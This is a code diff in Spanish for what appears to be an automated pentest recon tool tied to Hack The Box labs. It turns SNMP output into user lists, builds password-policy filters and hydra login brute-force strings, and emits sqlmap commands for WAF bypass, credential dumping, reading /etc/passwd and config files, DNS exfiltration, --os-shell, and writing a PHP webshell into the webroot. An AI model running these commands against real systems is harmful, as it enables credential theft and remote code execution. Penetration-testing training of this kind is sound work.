+# Un line genérico 'OID.N = STRING: "nombreUsuario"' en 1.3.6.1.4.1.77.1.2.25.* también vale:
+_SNMP_LANMGR_FALLBACK_RX = re.compile(r"1\.3\.6\.1\.4\.1\.77\.1\.2\.25[.\d]*\s*=\s*STRING:\s*\"?([A-Za-z0-9._\-$]+)\"?", re.I)
+# Software instalado: OID 1.3.6.1.2.1.25.6.3.1.2.N = STRING: "name-version" o "name_version"
+_SNMP_SW_RX = re.compile(r"1\.3\.6\.1\.2\.1\.25\.6\.3\.1\.2[.\d]*\s*=\s*STRING:\s*\"?([^\"\n]+?)\"?\s*$", re.I | re.M)
+
+
+def _parse_snmp_loot(snmp_text):
+    """Parsea la salida combinada de snmpwalk (varios OIDs) y devuelve:
+      {emails: [...], users: [...], software: [...], raw_lines: N}.
+    Puro. El llamante decide qué hace con cada lista (emails → pool AD; users → pool AD; software
+    → searchsploit_one por línea + cruce con _VERSION_CVES)."""
+    emails = set()
+    users = set()
+    software = []
+    for m in _SNMP_EMAIL_RX.finditer(snmp_text or ""):
+        emails.add(m.group(1).lower())
+    for m in _SNMP_LANMGR_USER_RX.finditer(snmp_text or ""):
+        users.add(m.group(1))
+    for m in _SNMP_LANMGR_FALLBACK_RX.finditer(snmp_text or ""):
+        users.add(m.group(1))
+    for m in _SNMP_SW_RX.finditer(snmp_text or ""):
+        name = m.group(1).strip()
+        if name and name not in software:
+            software.append(name)
+    # Descartar "palabras" demasiado cortas o que claramente no son usernames (Windows SID, GUID…)
+    users = {u for u in users if 2 <= len(u) <= 32 and not u.startswith("S-1-")}
+    return {"emails": sorted(emails), "users": sorted(users),
+            "software": software, "raw_lines": len((snmp_text or "").splitlines())}
+
+
+# A#6 Unified identity pool. Capa fina sobre _merge_write_ad_users que acepta identidades de
+# CUALQUIER fuente (finger, SMTP-VRFY, SNMP sysContact, emails web crawleados), normaliza
+# (strip "@dom" para quedarse con la parte local), dedup case-insensitive, y mergea al mismo
+# ad_users.txt. palantir ya tenía el merge; faltaba el embudo.
+def _normalize_identities(raw_list):
+    """Dada una lista de 'identidades crudas' (user, user@dom, DOM\\user, user$/uuser-adm),
+    devuelve los nombres locales UNIFICADOS para alimentar el pool (dedup case-insensitive,
+    parte local del email, desecha SIDs/basura). Puro."""
+    out = []
+    seen = set()
+    for raw in raw_list or []:
+        if not raw or not isinstance(raw, str):
+            continue
+        s = raw.strip()
+        if "@" in s:
+            s = s.split("@", 1)[0]
+        if "\\" in s:
+            s = s.rsplit("\\", 1)[-1]
+        s = s.strip()
+        if not s or len(s) > 64:
+            continue
+        # SIDs, GUIDs, cosas muy largas, caracteres raros
+        if s.startswith("S-1-") or re.match(r"^\{?[0-9a-f-]{32,}\}?$", s, re.I):
+            continue
+        if not re.match(r"^[A-Za-z0-9._\-$]+$", s):
+            continue
+        low = s.lower()
+        if low in seen:
+            continue
+        seen.add(low)
+        out.append(s)
+    return out
+
+
+def _merge_extra_identities(base, identities, label=""):
+    """Alimenta ad_users.txt con identidades de orígenes NO-AD (finger, SMTP, SNMP, web). Wrapper
+    best-effort sobre _merge_write_ad_users: normaliza, dedup, merge. Devuelve la longitud final
+    del pool. Nunca lanza — misma política que el merge que envuelve."""
+    norm = _normalize_identities(identities)
+    if not norm or not base:
+        return 0
+    try:
+        merged = _merge_write_ad_users(base, norm)
+    except OSError:
+        return 0
+    return len(merged)
+
+
+def _policy_filter_pipeline(policy):
+    """A#5a: construye la pipeline exacta `grep -E` que recorta un wordlist (CeWL/CUPP) a los
+    candidatos que CUMPLEN la política de contraseñas del dominio que `_parse_pass_pol` ya sacó.
+    Sin policy → filtro genérico 8 chars + 1 mayús + 1 dígito. Con policy → longitud mínima
+    REAL + complejidad REAL (si complex=0 se relaja a solo-longitud). Puro."""
+    min_len = 8
+    want_upper = want_digit = want_special = True
+    if policy:
+        try:
+            min_len = max(1, int(policy.get("min_len", 8)))
+        except (ValueError, TypeError):
+            min_len = 8
+        if policy.get("complex") == "0":
+            want_upper = want_digit = want_special = False
+    pipe = [f"grep -E '^.{{{min_len},}}$'"]
+    if want_upper:
+        pipe.append("grep -E '[A-Z]'")
+    if want_digit:
+        pipe.append("grep -E '[0-9]'")
+    if want_special:
+        pipe.append("grep -E '[^A-Za-z0-9]'")
+    return " | ".join(pipe)
+
+
+def _best_login_form(form_details, forms_urls):
+    """A#5b: de entre los form_details crawleados por katana, elige el que MÁS pinta tenga de
+    login real: POST + al menos un campo 'password-ish' + un campo 'user-ish'. Cae al primero
+    con form POST si ninguno casa, y a None si no hay. Puro."""
+    pw_rx = re.compile(r"^(pass|passwd|password|pwd|psw|pw)$", re.I)
+    us_rx = re.compile(r"^(user|username|login|email|mail|name|uid|account)$", re.I)
+    best = None
+    for fd in form_details or []:
+        if not isinstance(fd, dict):
+            continue
+        if (fd.get("method") or "").upper() != "POST":
+            continue
+        params = [str(p) for p in (fd.get("parameters") or [])]
+        if not params:
+            continue
+        has_pw = any(pw_rx.match(p) for p in params)
+        has_us = any(us_rx.match(p) for p in params)
+        if has_pw and has_us:
+            return fd
+        if has_pw and best is None:
+            best = fd
+    if best is None and form_details:
+        best = next((fd for fd in form_details
+                     if isinstance(fd, dict) and (fd.get("method") or "").upper() == "POST"
+                     and (fd.get("parameters") or [])), None)
+    return best
+
+
+def _hydra_form_string(form_detail, failure_probe=None):
+    """A#5b: construye la cadena 'http-post-form' REAL para hydra a partir del form_detail
+    (campos + CSRF token real) y, si lo tenemos, el substring de fallo probado (failure_probe).
+    Devuelve (host, port, ssl_flag, path, form_string) o None si no se puede construir.
+    Puro. El llamante compone 'hydra -L … -P … host -s port[-S] http-post-form "<form_string>"'."""
+    if not form_detail or not isinstance(form_detail, dict):
+        return None
+    import urllib.parse as _up
+    action = form_detail.get("action") or ""
+    params = [str(p) for p in (form_detail.get("parameters") or []) if p]
+    if not params:
+        return None
+    try:
+        pu = _up.urlsplit(action)
+    except ValueError:
+        return None
+    path = pu.path or "/"
+    try:
+        port = pu.port
+    except ValueError:
+        port = None
+    port = port or (443 if pu.scheme == "https" else 80)
+    ssl = pu.scheme == "https"
+    # Elige campo usuario y campo password (reusa mismas regex que _best_login_form)
+    pw_rx = re.compile(r"^(pass|passwd|password|pwd|psw|pw)$", re.I)
+    us_rx = re.compile(r"^(user|username|login|email|mail|name|uid|account)$", re.I)
+    csrf_rx = _CSRF_NAME_RX   # definida en el bloque sqli_recos, reusar
+    pw_field = next((p for p in params if pw_rx.match(p)), "password")
+    us_field = next((p for p in params if us_rx.match(p)), "username")
+    body_parts = []
+    for p in params:
+        if p == pw_field:
+            body_parts.append(f"{p}=^PASS^")
+        elif p == us_field:
+            body_parts.append(f"{p}=^USER^")
+        elif csrf_rx.search(p):
+            # Token CSRF → hydra necesita el valor DINÁMICO (hay que leer la respuesta del GET
+            # previo y reinyectarlo). Marca el campo con <CSRF> y en el comentario se explica.
+            body_parts.append(f"{p}=<CSRF-del-GET-previo>")
+        else:
+            body_parts.append(f"{p}=1")
+    body = "&".join(body_parts)
+    fail = (failure_probe or "credenciales inválidas").replace('"', r'\"')
+    form_string = f"{path}:{body}:F={fail}"
+    return {"host": pu.hostname or "", "port": port, "ssl": ssl,
+            "path": path, "body": body, "fail": fail,
+            "form_string": form_string, "fields": params}
+
+
+def _wordlist_recos(url, forms=None, emails=None, policy=None, form_details=None,
+                    failure_probe=None):
     """Recomendaciones de wordlists A MEDIDA tras un crawl web (--crawl): en vez de tirar
     SIEMPRE de rockyou/SecLists genéricas, el siguiente paso natural es construir un diccionario
     pegado al objetivo con lo que el propio crawling ya destapó. CeWL raspa las palabras REALES
     del mismo sitio (jerga, productos, nombres internos); Username Anarchy convierte un nombre
     en candidatos de usuario; CUPP convierte un perfil OSINT en contraseñas. Si katana vio
     formularios (superficie de login), se cierra el círculo con hydra contra ESE login usando la
-    lista a medida. Puro → testable sin red: devuelve la lista de next-steps (strings), no ejecuta
-    nada. Encaja el flujo del módulo HTB 'Custom Wordlists' (CeWL/Username Anarchy/CUPP → hydra)."""
+    lista a medida y los campos REALES (A#5b). Si tenemos la pass-policy del dominio, el filtro
+    con grep adapta long. mínima/complejidad a la política REAL del objetivo (A#5a, no el genérico
+    8-char-plus-mayus que antes iba hardcoded). Puro → testable sin red: devuelve la lista de
+    next-steps (strings), no ejecuta nada. Encaja el flujo HTB 'Custom Wordlists' (CeWL/Username
+    Anarchy/CUPP → filtro policy-aware → hydra form-REAL)."""
     recos = []
     # CeWL: el acompañante natural de katana — crawlea el MISMO sitio y saca un diccionario con las
     # palabras que de verdad aparecen en él, mucho más certero que una lista genérica para brute-force.
@@ -5279,12 +6523,37 @@ def _wordlist_recos(url, forms=None, emails=None):
         recos.append(
             "username-anarchy <nombre> <apellido> > users.txt   # nombre real → candidatos de usuario "
             "(jsmith/j.smith/smithj/…) cuando no conoces el formato de cuenta del objetivo")
-    # CUPP: perfil OSINT (fechas, mascota, empresa, aficiones) → contraseñas a medida; luego se filtran
-    # a la política de contraseñas del objetivo con grep antes de dárselas a hydra.
-    recos.append(
-        "cupp -i   # perfil OSINT (nombre/fechas/mascota/empresa) → contraseñas a medida; fíltralas a la "
-        "política con: grep -E '^.{8,}$' jane.txt | grep -E '[A-Z]' | grep -E '[0-9]' > pass.txt")
-    # Si katana vio un formulario, cerramos el círculo: hydra al login con la lista A MEDIDA, no rockyou.
+    # A#5a — filtro policy-aware (en vez del hardcoded '8 chars + mayus + digito'):
+    pipeline = _policy_filter_pipeline(policy)
+    if policy:
+        thr = policy.get("lockout_threshold", "?")
+        recos.append(
+            f"cupp -i   # perfil OSINT (nombre/fechas/mascota/empresa) → contraseñas a medida; "
+            f"filtra a la POLÍTICA REAL del dominio (min_len={policy.get('min_len', '?')}, "
+            f"complex={policy.get('complex', '?')}, lockout={thr}): "
+            f"cat jane.txt | {pipeline} > pass.txt")
+    else:
+        recos.append(
+            f"cupp -i   # perfil OSINT (nombre/fechas/mascota/empresa) → contraseñas a medida; filtra a "
+            f"la política (genérico: 8 chars + mayús + dígito + especial): cat jane.txt | {pipeline} > pass.txt")
+    # A#5b — si tenemos form_details (preferido), construye el hydra con los campos REALES.
+    best = _best_login_form(form_details, forms) if form_details else None
+    if best:
+        h = _hydra_form_string(best, failure_probe)
+        if h:
+            host_arg = h["host"] or url
+            ssl_arg = " -S" if h["ssl"] else ""
+            note_csrf = " + token CSRF detectado (hydra necesitará el valor dinámico — captura con -w o módulo propio)" if "<CSRF-del-GET-previo>" in h["body"] else ""
+            if failure_probe:
+                fail_src = f" (fallo PROBADO: '{failure_probe[:50]}')"
+            else:
+                fail_src = " (fallo por defecto: ajusta a mano al mensaje real de la app)"
+            recos.append(
+                f"hydra -L users.txt -P cewl.txt {host_arg} -s {h['port']}{ssl_arg} http-post-form "
+                f"\"{h['form_string']}\"   # campos REALES del form crawleado: {', '.join(h['fields'][:6])}"
+                f"{fail_src}{note_csrf}")
+            return recos
+    # Fallback (sin form_details): mismo string que antes, basado en 'forms' (URL de página).
     if forms:
         import urllib.parse
         pu = urllib.parse.urlsplit(sorted(forms)[0])
@@ -5302,12 +6571,27 @@ def _wordlist_recos(url, forms=None, emails=None):
     return recos
 
 
+# Mecanismos "anti-automatización" que hacen que sqlmap reporte un parámetro como "not dynamic"/"not
+# injectable" aunque SÍ sea vulnerable (el fallo es PREVIO a la capa SQL). Dos familias, mismo síntoma,
+# switch distinto (casos reales HTB 'Bypassing Web Application Protections'):
+#   · TOKEN anti-CSRF validado contra algo emitido antes → --csrf-token (renueva leyendo la respuesta →
+#     fuerza single-thread). sqlmap solo lo autodetecta si el NOMBRE lleva csrf/xsrf/token; ampliamos a
+#     variantes leetspeak (t0ken/tok3n/c5rf) y a nombres habituales que no llevan esas substrings.
+_CSRF_NAME_RX = re.compile(r"c[s5]rf|x[s5]rf|t[0o]k[3e]n|nonce|authenticity|synchroniz", re.I)
+#   · VALOR único exigido por petición (anti-replay/anti-automatización): NO hay que leer nada, solo no
+#     repetir el valor → --randomize=<param> (nuevo valor por petición → SÍ compatible con --threads).
+_UNIQ_NAME_RX = re.compile(
+    r"^(uid|guid|uuid|rnd|rand|random|ts|cb|seq|salt|cnt|counter)$|timestamp|nocache|cachebust|unique|uniq|req(uest)?id",
+    re.I)
+
+
 def _sqli_recos(param_urls=None, form_details=None, forms=None, base_url=None, limit=5):
     """Recomendaciones de sqlmap para los puntos de inyección que el crawl (--crawl/katana) ya
     destapó: URLs con parámetros GET y formularios POST. SOLO recomienda — NUNCA ejecuta sqlmap
     ni ninguna consulta SQL (puro: devuelve una lista de strings, cero red/subprocesos). Cubre el
     flujo completo de los módulos HTB 'SQL Injection Fundamentals' + 'SQLMap Essentials':
-      1) detección por GET y por formulario POST (campos reales, token anti-CSRF, login→payloads OR),
+      1) detección por GET y por formulario POST (campos reales; mecanismos anti-automatización: token
+         anti-CSRF con nombre DISFRAZADO 't0ken'→--csrf-token, valor único 'uid'→--randomize; login→OR),
       2) petición autenticada/compleja con -r (Burp) y cookie injection,
       3) tuning/evasión cuando no detecta (--level/--risk/--technique/--parse-errors/--tamper/--dbms),
       4) enumeración SOLO si confirma (banner/current-*/is-dba/passwords/schema/search/dump),
@@ -5320,11 +6604,28 @@ def _sqli_recos(param_urls=None, form_details=None, forms=None, base_url=None, l
     forms = forms or []
 
     # 1) Parámetros GET: cada URL con ?x= que vio el crawl es un punto de inyección candidato.
+    import urllib.parse as _up
     for u in param_urls[:limit]:
-        recos.append(
+        line = (
             f'sqlmap -u "{u}" --batch --random-agent   # SQLi en los parámetros GET de esta URL que vio '
             "katana (--batch: sin preguntas; --random-agent: evita la blacklist del User-Agent de sqlmap). "
             "A mano: añade ' al valor → ¿error SQL? = candidato. -p <param> fija un parámetro concreto")
+        # Si entre los params hay un valor único anti-automatización (uid/rnd/ts…) o un token anti-CSRF, sqlmap
+        # puede dar el param real como "not dynamic"/"not injectable" aunque SÍ lo sea → avisamos del switch.
+        try:
+            _names = list(_up.parse_qs(_up.urlsplit(u).query, keep_blank_values=True))
+        except ValueError:
+            _names = []
+        _uq = next((n for n in _names if _UNIQ_NAME_RX.search(n)), None)
+        _tk = next((n for n in _names if _CSRF_NAME_RX.search(n)), None)
+        if _uq:
+            line += (f". OJO: si sale 'not dynamic'/'not injectable' pese a serlo, '{_uq}' puede ser un valor "
+                     f"único exigido por petición (anti-automatización) → --randomize={_uq} (valor nuevo por "
+                     "petición, sin leer la respuesta → compatible con --threads)")
+        if _tk:
+            line += (f". Si '{_tk}' es un token anti-CSRF (validado contra algo emitido antes) → "
+                     f'--csrf-token="{_tk}" (renueva leyendo cada respuesta → fuerza single-thread)')
+        recos.append(line)
 
     # 2) Formularios POST con campos reales → --data con cada campo. Marca token anti-CSRF y detecta logins.
     seen_data = set()
@@ -5337,7 +6638,12 @@ def _sqli_recos(param_urls=None, form_details=None, forms=None, base_url=None, l
         if data in seen_data:
             continue
         seen_data.add(data)
-        csrf = next((p for p in fp if re.search(r"csrf|xsrf|token", p, re.I)), None)
+        # Dos familias anti-automatización con el MISMO síntoma ("not injectable" pese a serlo), switch distinto
+        # (ver _CSRF_NAME_RX / _UNIQ_NAME_RX): token anti-CSRF con nombre disfrazado (t0ken…) → --csrf-token;
+        # valor único exigido por petición (uid/rnd/ts…) → --randomize. sqlmap autodetecta el token solo si el
+        # nombre lleva csrf/xsrf/token, así que ampliamos la detección a ambas familias y avisamos del switch.
+        csrf = next((p for p in fp if _CSRF_NAME_RX.search(p)), None)
+        uniq = next((p for p in fp if p != csrf and _UNIQ_NAME_RX.search(p)), None)
         extra = f' --csrf-token="{csrf}"' if csrf else ""
         login = (any(re.search(r"user|email|login|name", p, re.I) for p in fp)
                  and any(re.search(r"pass|pwd", p, re.I) for p in fp))
@@ -5345,7 +6651,16 @@ def _sqli_recos(param_urls=None, form_details=None, forms=None, base_url=None, l
         if login:
             tips.append("login: --risk=3 (payloads OR) y a mano ' or '1'='1 (o admin' -- -) en user/pass")
         if csrf:
-            tips.append("si el token se renueva por página: añade --csrf-url=<url_del_formulario>")
+            tips.append(f"'{csrf}' parece token anti-CSRF → --csrf-token lo renueva leyéndolo de cada "
+                        "respuesta (si además cambia de página: --csrf-url=<url_del_form>); OJO: --csrf-token "
+                        "fuerza single-thread (incompatible con --threads)")
+        if uniq:
+            tips.append(f"'{uniq}' parece un valor único anti-automatización (NO un token) → --randomize={uniq} "
+                        "(valor nuevo por petición, sin leer la respuesta → SÍ compatible con --threads)")
+        if not csrf and not uniq and len(fp) >= 2 and not login:
+            tips.append("si sqlmap dice 'not injectable' aquí pese a serlo, sospecha de un mecanismo anti-"
+                        "automatización con el nombre DISFRAZADO: token validado antes → --csrf-token=<campo> "
+                        "(single-thread), o valor único por petición → --randomize=<campo> (compatible --threads)")
         if "multipart" in (fd.get("enctype") or "").lower():
             tips.append("form multipart: mejor captúralo con Burp y pásalo con -r (sqlmap maneja multipart mejor)")
         tip = "; ".join(tips) or "ajusta los valores si la app espera un formato concreto"
@@ -5381,38 +6696,85 @@ def _sqli_recos(param_urls=None, form_details=None, forms=None, base_url=None, l
         "sqlmap -r request.txt --batch --random-agent   # endpoints tras login o con token anti-CSRF: captura la "
         "petición con Burp (botón derecho → Copy to file; trae cookies de sesión y headers) y pásala entera. "
         'Cookie injection: --cookie="id=1*" (el * marca dónde inyectar). API JSON: --data \'{"id":1}\' '
-        "(sqlmap detecta el JSON solo y prueba cada campo)")
+        '(sqlmap detecta el JSON solo). Auth HTTP 401: --auth-type=Basic|Digest|NTLM --auth-cred="user:pass". '
+        'Verlo/reenviarlo por Burp: --proxy="http://127.0.0.1:8080"')
+
+    # N3) Puntos que sqlmap NO prueba por defecto (hay que apuntarlos a mano): cabeceras y parámetro en la RUTA.
+    _uref = ((param_urls[0] if param_urls else "") or base_url
+             or (form_details[0].get("action") if form_details else "") or (forms[0] if forms else "") or "")
+    recos.append(
+        f'sqlmap -u "{_uref}" --batch --level=5   # sqlmap NO prueba cabeceras salvo que subas --level: Cookie@2, '
+        "User-Agent/Referer@3, Host@5 (sinks: logging/analytics/panel 'visitor'). Las cabeceras de IP NO se prueban a "
+        'NINGÚN level → márcalas a mano: -H "X-Forwarded-For: 1*" (+X-Real-IP/True-Client-IP; sinks: geo/ban/'
+        'rate-limit — CVE-2017-12650 Loginizer). Parámetro en la RUTA (REST): márcalo con * → -u ".../api/user/1*" '
+        "(sqlmap no prueba la ruta sola — CVE-2025-58450 pREST)")
+
+    # N5) Second-order (payload en una request, oráculo en OTRA) y exfiltración out-of-band cuando es ciego total.
+    recos.append(
+        "sqlmap -r guardar.txt -p <campo> --second-req disparar.txt --batch   # second-order: el payload se GUARDA "
+        "al enviar una request (registro/perfil/feedback) y el error/oráculo solo aparece al RENDERIZAR otra página "
+        "(panel admin, 'últimos visitantes', ver perfil) → sqlmap re-pide esa página tras cada prueba (--second-req, o "
+        "--second-url <url>). Ciego TOTAL sin diff ni tiempo fiable → exfil por DNS: --dns-domain=interactsh")
 
     # 5) Si no detecta de primeras — rama 1: sube boundaries/vectores, enseña el error del DBMS, fuerza técnica, evade WAF.
     recos.append(
         f'sqlmap {anchor} --batch --level=5 --risk=3 --parse-errors   # si no detecta nada: amplía boundaries/'
-        "vectores (los payloads OR del login SOLO se prueban con --risk=3) y enseña el error del DBMS; fuerza "
-        "técnica con --technique=BEU; con WAF: --tamper=space2comment,between,randomcase (o --skip-waf); motor "
-        "conocido: --dbms=MySQL|MSSQL|PostgreSQL|Oracle|SQLite")
+        "vectores y enseña el error del DBMS. --risk=3 añade los payloads OR (¡OJO: un OR sobre un UPDATE/DELETE "
+        "puede modificar TODAS las filas!); --level sube la cobertura (Cookie@2, User-Agent/Referer@3, Host@5). "
+        "Fuerza técnica con --technique=BEU; con WAF: --tamper=space2comment,between,randomcase (o --skip-waf); "
+        "motor conocido: --dbms=MySQL|MSSQL|PostgreSQL|Oracle|SQLite")
 
     # 5b) Rama 2 (afinado manual): boundary raro o filtro de palabras → probar A MANO en el navegador antes que a ciegas.
     recos.append(
         f'sqlmap {anchor} --batch --prefix="\')" --suffix="-- -"   '
-        "# si ni --level=5 detecta: boundary NO estándar → cierra el valor A MANO en el navegador mirando el error "
-        "SQL y pásalo con --prefix/--suffix; si AND/OR está filtrado → tira de UNION (--technique=U, o a mano "
-        'id=0 UNION SELECT 1,2,3,...). Enumeración rota en tablas pequeñas: --sql-query="SELECT id,content FROM <tabla>". '
-        "Tras cambiar opciones re-testea limpio con --flush-session; si el endpoint responde != 200 con auth: --ignore-code=401")
+        "# si ni --level=5 detecta: boundary NO estándar → cierra el valor A MANO mirando el error SQL y pásalo con "
+        "--prefix/--suffix (prueba sufijos -- -, #, %23). Si AND/OR está filtrado → UNION (--technique=U; muchas "
+        "columnas: --union-cols=1-20; si NULL está filtrado: --union-char=0x66). Tablas pequeñas: "
+        '--sql-query="SELECT id,content FROM <tabla>". Tras cambiar opciones: --flush-session; endpoint !=200 con auth: --ignore-code=401')
+
+    # N1) "not injectable" PESE a serlo: casi siempre falta el ORÁCULO (cómo distinguir TRUE/FALSE) o la forma del payload.
+    recos.append(
+        f'sqlmap {anchor} --batch --string="<texto SOLO en la página TRUE>"   # si sqlmap dice "content unstable"/'
+        '"unable to find dynamic content" pero A MANO ves diferencia, dale TÚ el oráculo: --string (o --not-string, '
+        "--regexp, --code=200, --text-only, --titles). Ciego sin diff ni error → time-based aislado: --technique=T "
+        '--time-sec=10 (--disable-stats si hay lag). Si el dump sale basura / "Illegal mix of collations": --hex o --no-cast')
+
+    # N2) Tercera familia anti-automatización (además de --csrf-token [token] y --randomize [valor único]): valor COMPUTADO.
+    recos.append(
+        f'sqlmap {anchor} --batch --eval="import hashlib; h=hashlib.md5(id.encode()).hexdigest()"   # si un parámetro '
+        "es un valor COMPUTADO por petición (firma/hmac/hash/nonce derivado de otro campo) y sin recalcularlo todo sale "
+        "'not injectable': --eval lo regenera en cada request. OJO: sqlmap moderno IGNORA --eval salvo que lo lances con "
+        "la env-var → SQLMAP_UNSAFE_EVAL=1 sqlmap ... Complementa --csrf-token (token con nombre) y --randomize (valor único)")
+
+    # N4) Bypass de WAF por TIPO: sqlmap imprime el WAF que detecta solo → elige el tamper según él (y el DBMS).
+    recos.append(
+        f'sqlmap {anchor} --batch --tamper=modsecurityversioned,space2comment,randomcase --dbms=mysql   # elige el '
+        "tamper por WAF: ModSecurity+MySQL→modsecurityversioned/space2hash; IIS/ASP.NET→charunicodeencode + --hpp; "
+        "filtra '='→equaltolike (NO en PostgreSQL); 'decode-once'→chardoubleencode; backend base64→base64encode. "
+        "Cuerpo troceado: --chunked. Payload crudo (ruta/backend quisquilloso): --skip-urlencode. Rate/IP-ban: "
+        "--delay=2 --safe-url=<url> --safe-freq=10, --random-agent, --tor o --proxy-file. 403/406 mal leído como 'no "
+        "vuln': --ignore-code=403 (NO es bypass en sí; combínalo con un tamper)")
 
     # 6) Enumeración — SOLO tras confirmar la SQLi (sqlmap reutiliza la sesión, no vuelve a detectar).
     recos.append(
         f'sqlmap {anchor} --batch --banner --current-user --current-db --is-dba --users --passwords --privileges   # SOLO '
         "si confirma: versión/usuario/BD actual, si es DBA, y los usuarios/hashes DEL DBMS (--passwords; los crackea solo "
-        "con su diccionario). Estructura: --schema; localizar (sin saber el nombre exacto): --search -C pass / --search -T "
-        "user; volcar: --dbs → -D <db> --tables → -D <db> -T <tabla> --columns → --dump (-C col1,col2 / --where / "
-        "--dump-format=sqlite — y --dump AUTOCRACKEA también las columnas con pinta de hash de la tabla de la app, "
-        "no solo --passwords); todo: --all")
+        "con su diccionario). Estructura: --schema; localizar sin saber el nombre: --search -C pass,password,token / "
+        "--search -T user,admin. Volcar: --dbs → -D <db> --tables → -D <db> -T <tabla> --columns → --dump (dirigido y "
+        "rápido en ciego: -C col1,col2 --where=\"...\", --start/--stop pagina tablas grandes; --dump AUTOCRACKEA las "
+        "columnas con pinta de hash de la app, no solo --passwords; --dump-format=sqlite|jsonl|html). Todo: --all. SQL "
+        "a mano: --sql-shell. OJO SQLite: no hay users/privilegios/is-dba; Oracle: enumera por ALL_*/DBA_*")
 
     # 7) Explotación del SO — SOLO si el usuario de la BD es DBA (lectura/escritura de ficheros → RCE).
     recos.append(
-        f'sqlmap {anchor} --batch --is-dba --file-read "/etc/passwd"   # SOLO si --is-dba=True: lee ficheros del host; '
-        "webshell: --file-write shell.php --file-dest /var/www/html/sh.php (webroot de Apache); shell directa: --os-shell "
-        '(un comando: --os-cmd="id"; --technique=E si UNION no da salida; en MSSQL tira de xp_cmdshell). PHP+MySQL suele '
-        "bloquear stacked queries → si --os-shell falla, cae a --file-write de una webshell en el webroot")
+        f'sqlmap {anchor} --batch --is-dba --file-read "/etc/passwd"   # SOLO si --is-dba (file/OS SOLO en MySQL/'
+        "PostgreSQL/MSSQL — NUNCA Oracle/SQLite). El file-read va por el MOTOR: si es DBA (p.ej. root@localhost) lee "
+        "TODO el FS, incluso FUERA del webroot → roba configs con credenciales (wp-config.php/.env/web.config/my.cnf) "
+        'y flags fuera de /var/www. RCE: --os-shell (un comando: --os-cmd="id"); necesita stacked queries (la letra S '
+        "en --technique). MySQL: prueba UDF (sys_exec) y si el user del proceso no puede escribir el .so cae SOLO a un "
+        "web-backdoor PHP en el webroot → corres como www-data (NO root, aunque la BD sea DBA). MSSQL: xp_cmdshell "
+        "(sqlmap lo re-habilita solo). PostgreSQL: superuser; si el --os-shell automático falla → --sql-shell/manual. "
+        "Fallback universal: --file-write shell.php --file-dest /var/www/html/sh.php")
 
     return recos
 
@@ -5998,7 +7360,60 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
                 # una wordlist A MEDIDA con lo que el propio sitio acaba de destapar (CeWL raspa sus
                 # palabras; Username Anarchy/CUPP perfilan usuario/contraseña) y cerrar con hydra contra
                 # el login que vio katana. Ver _wordlist_recos / módulo HTB 'Custom Wordlists'.
-                res["next"] += _wordlist_recos(url, crawled["forms"], all_emails)
+                # A#5b: ya le pasamos los form_details REALES (con campos y CSRF detectado) para
+                # que _hydra_form_string construya la cadena http-post-form correcta — no el
+                # placeholder genérico 'username=^USER^&password=^PASS^'. policy/failure_probe
+                # son opcionales: se enriquecerán cuando crucemos esto con la pass-policy del AD
+                # (fp_smb/ldap ya la deja en res["findings"]) o cuando se haga un probe del form.
+                res["next"] += _wordlist_recos(url, crawled["forms"], all_emails,
+                                               form_details=crawled["form_details"])
+                # A#6 unified identity pool: emails crawleados → ad_users.txt (parte local). base viene
+                # del arg hostname; usamos el directorio padre de commands.log si no tenemos uno dedicado.
+                try:
+                    _base = Path(_commands_log() or ".").parent if _commands_log() else None
+                    if _base and all_emails:
+                        _merge_extra_identities(str(_base), list(all_emails), label=f"web@{ip}:{port}")
+                except (OSError, AttributeError):
+                    pass
+                # A#4 version→CVE: pasa el whatweb_out por la tabla curada por si hay un CMS/
+                # componente con versión conocida vulnerable (PRTG/CF/vsftpd/etc. detectables aquí).
+                for _hit in _banner_cves(whatweb_out):
+                    res["findings"].append((_hit["severity"],
+                        f"Web {port}: {_hit['desc']} (versión detectada: {_hit['version']}) — {_hit['cve']}"))
+                    res["next"].append(f"{_hit['cmd']}   # CVE {_hit['cve']}")
+                # A#11 cloud-storage passivo: escanea el source HTML descargado buscando S3/Azure Blob/GCS.
+                _cloud_all = set()
+                for _u in crawled["urls"][:40]:
+                    _cs, _ch, _cb = _http_get(_u)
+                    for _hit in _cloud_storage_hits(_cb):
+                        _cloud_all.add((_hit["provider"], _hit["bucket"]))
+                if _cloud_all:
+                    for _prov, _bk in sorted(_cloud_all):
+                        _bk_disp = _bk or "?"
+                        res["findings"].append(("alta",
+                            f"Cloud storage detectado: {_prov.upper()} bucket '{_bk_disp}' referenciado en el HTML — "
+                            "revisa si es público (NoSuchBucket / listado sin auth)"))
+                        if _prov == "s3":
+                            res["next"].append(f"curl -sI https://{_bk_disp}.s3.amazonaws.com/   # bucket S3: HEAD read-only")
+                        elif _prov == "azure":
+                            res["next"].append(f"curl -s 'https://{_bk_disp}.blob.core.windows.net/?comp=list'   # Azure Blob: listar read-only")
+                        elif _prov == "gcs":
+                            res["next"].append(f"curl -s 'https://storage.googleapis.com/{_bk_disp}?prefix='   # GCS: listar read-only")
+                # A#14 upload-form bypass recommender: pasiva, flag multipart+file.
+                _up_forms = [fd for fd in crawled["form_details"] if _is_upload_form(fd)]
+                for _fd in _up_forms[:3]:
+                    res["findings"].append(("alta",
+                        f"Upload form {port}: {_fd.get('action', '?')} (multipart + campo file) — matriz de bypass en los pasos"))
+                    res["next"] += _upload_bypass_tips(_fd.get("action", url))
+                # A#15 verb tampering: UN OPTIONS a la raíz + flags si GET da 401/403.
+                _opt_status, _opt_hdrs, _ = _http_get(url, method="OPTIONS")
+                _opt_allow = (_opt_hdrs or {}).get("allow", "")
+                _root_status, _root_hdrs, _root_body = _http_get(url)
+                _vt = _verb_tamper_tips(url, _root_status, _opt_allow)
+                if _vt:
+                    res["findings"].append(("media",
+                        f"HTTP methods {port}: OPTIONS→{_opt_status}, Allow='{_opt_allow[:80]}'; raíz GET→{_root_status} — ver verb-tampering en los pasos"))
+                    res["next"] += _vt
                 # SQL injection (SOLO recomienda sqlmap, NUNCA lo ejecuta ni lanza consultas): los
                 # parámetros GET que vio el crawl + los 'script.php?param=' escondidos DENTRO del JS
                 # (que katana no visita solo) son puntos de inyección candidatos; los formularios POST,
@@ -6014,6 +7429,38 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
                         f"Katana {port}: {len(get_cands)} endpoint(s) con parámetros GET — candidatos a "
                         "SQL injection (sqlmap recomendado en los pasos, NO ejecutado)"))
                 res["next"] += _sqli_recos(get_cands, crawled["form_details"], crawled["forms"], base_url=url)
